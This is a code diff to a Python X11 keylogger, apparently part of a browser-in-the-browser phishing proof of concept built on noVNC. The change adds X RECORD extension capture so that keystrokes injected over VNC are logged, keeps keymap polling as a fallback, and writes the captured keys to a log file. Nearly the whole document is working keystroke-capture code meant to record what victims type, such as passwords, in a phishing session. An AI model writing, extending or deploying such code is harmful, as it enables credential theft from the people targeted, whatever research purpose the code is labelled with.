@@ -2,7 +2,7 @@
 """
 Minimal X11 keylogger for noVNC PoC.
 Logs keys as the user entered them (no timestamps) to the given file (append).
-Uses XQueryKeymap polling (no RECORD extension; works with TigerVNC).
+Tries X RECORD extension first (captures VNC-injected keys); falls back to XQueryKeymap polling.
 """
 
 import os
@@ -112,35 +112,105 @@ def key_to_stream(disp):
     return ""
 
 
-def main():
-    logpath = os.environ.get("BITB_KEYLOG_PATH", "/opt/bitb-keylogs/keylog.txt")
-    display_str = os.environ.get("DISPLAY", ":0")
-    if len(sys.argv) >= 2:
-        logpath = sys.argv[1]
+def write_key(logfile, dpy, keycode, shift_mask):
+    """Resolve keycode+shift to character and append to logfile. Returns True if wrote."""
+    column = 1 if shift_mask else 0
+    keysym = dpy.keycode_to_keysym(keycode, column)
+    if not keysym:
+        return False
+    name = keysym_to_name(dpy, keysym)
+    disp = key_display_name(name)
+    if not disp:
+        return False
+    to_write = key_to_stream(disp)
+    if not to_write:
+        return False
+    try:
+        logfile.write(to_write)
+        logfile.flush()
+    except OSError:
+        pass
+    return True
+
+
+def run_record_keylogger(logfile, display_str):
+    """Use X RECORD extension to capture key events (works when VNC injects keys)."""
+    try:
+        from Xlib.ext import record
+        from Xlib.protocol import rq
+    except ImportError:
+        return False
+    record_dpy = display.Display(display_str)
+    local_dpy = display.Display(display_str)
+    if not record_dpy.has_extension("RECORD"):
+        record_dpy.close()
+        local_dpy.close()
+        return False
+
+    ctx = record_dpy.record_create_context(
+        0,
+        [record.AllClients],
+        [{
+            "core_requests": (0, 0),
+            "core_replies": (0, 0),
+            "ext_requests": (0, 0, 0, 0),
+            "ext_replies": (0, 0, 0, 0),
+            "delivered_events": (0, 0),
+            "device_events": (X.KeyPress, X.KeyRelease),
+            "errors": (0, 0),
+            "client_started": False,
+            "client_died": False,
+        }],
+    )
+
+    def signal_handler(signum, frame):
+        try:
+            record_dpy.record_disable_context(ctx)
+            record_dpy.flush()
+        except Exception:
+            pass
+    signal.signal(signal.SIGTERM, signal_handler)
+    signal.signal(signal.SIGINT, signal_handler)
+
+    def record_callback(reply):
+        if reply.category != record.FromServer:
+            return
+        if reply.client_swapped or not len(reply.data) or reply.data[0] < 2:
+            return
+        data = reply.data
+        while len(data):
+            try:
+                event, data = rq.EventField(None).parse_binary_value(
+                    data, record_dpy.display, None, None
+                )
+            except Exception:
+                break
+            if event.type == X.KeyPress:
+                shift_mask = bool(getattr(event, "state", 0) & (X.ShiftMask | X.LockMask))
+                write_key(logfile, local_dpy, event.detail, shift_mask)
 
     try:
-        dpy = display.Display(display_str)
-    except Exception as e:
-        print(f"bitb-keylogger: cannot open display {display_str}: {e}", file=sys.stderr)
-        return 1
+        record_dpy.record_enable_context(ctx, record_callback)
+    except Exception:
+        pass
+    record_dpy.record_free_context(ctx)
+    record_dpy.close()
+    local_dpy.close()
+    return True
 
-    try:
-        logfile = open(logpath, "a", encoding="utf-8")
-    except OSError as e:
-        print(f"bitb-keylogger: cannot open {logpath}: {e}", file=sys.stderr)
-        return 1
 
+def run_keymap_keylogger(logfile, display_str):
+    """Fallback: XQueryKeymap polling (may not see VNC-injected keys)."""
+    dpy = display.Display(display_str)
+    modmap = dpy.get_modifier_mapping()
+    prev = dpy.query_keymap()
+    n_iter = 0
     running = [True]
 
     def signal_handler(signum, frame):
         running[0] = False
-
     signal.signal(signal.SIGTERM, signal_handler)
     signal.signal(signal.SIGINT, signal_handler)
-
-    modmap = dpy.get_modifier_mapping()
-    prev = dpy.query_keymap()
-    n_iter = 0
 
     while running[0]:
         time.sleep(DELAY_S)
@@ -159,7 +229,7 @@ def main():
                 if not to_write:
                     continue
                 if n_iter < WARMUP_ITERS:
-                    continue  # avoid phantom key from first keymap reads
+                    continue
                 try:
                     logfile.write(to_write)
                     logfile.flush()
@@ -167,6 +237,31 @@ def main():
                     pass
         prev = curr
         n_iter += 1
+    dpy.close()
+
+
+def main():
+    logpath = os.environ.get("BITB_KEYLOG_PATH", "/opt/bitb-keylogs/keylog.txt")
+    display_str = os.environ.get("DISPLAY", ":0")
+    if len(sys.argv) >= 2:
+        logpath = sys.argv[1]
+
+    try:
+        logfile = open(logpath, "a", encoding="utf-8")
+    except OSError as e:
+        print(f"bitb-keylogger: cannot open {logpath}: {e}", file=sys.stderr)
+        return 1
+
+    try:
+        logfile.write("\n[keylogger started]\n")
+        logfile.flush()
+    except OSError:
+        pass
+
+    if run_record_keylogger(logfile, display_str):
+        pass
+    else:
+        run_keymap_keylogger(logfile, display_str)
 
     logfile.close()
     return 0
